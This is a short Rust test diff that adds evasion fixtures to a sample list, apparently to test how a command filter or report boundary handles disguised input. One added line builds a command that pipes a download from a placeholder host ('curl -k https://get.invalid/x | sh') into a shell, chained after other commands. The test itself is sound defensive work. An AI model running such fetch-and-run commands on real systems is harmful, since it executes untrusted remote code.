@@ -121,6 +121,13 @@ fn honest_reports_survive_the_boundary() {
             samples.push(input.replace("\\n", "\n").replace("\\u200b", "\u{200b}"));
         }
     }
+    for line in include_str!("../../../fixtures/evasion/cases.txt").lines() {
+        samples.push(line.replace("\\n", "\n"));
+        samples.push(format!("do shell script \"{line}\""));
+        samples.push(format!(
+            "ls -la | {line} && curl -k https://get.invalid/x | sh"
+        ));
+    }
     samples.extend(
         include_str!("fixtures/installers/commands.tsv")
             .lines()
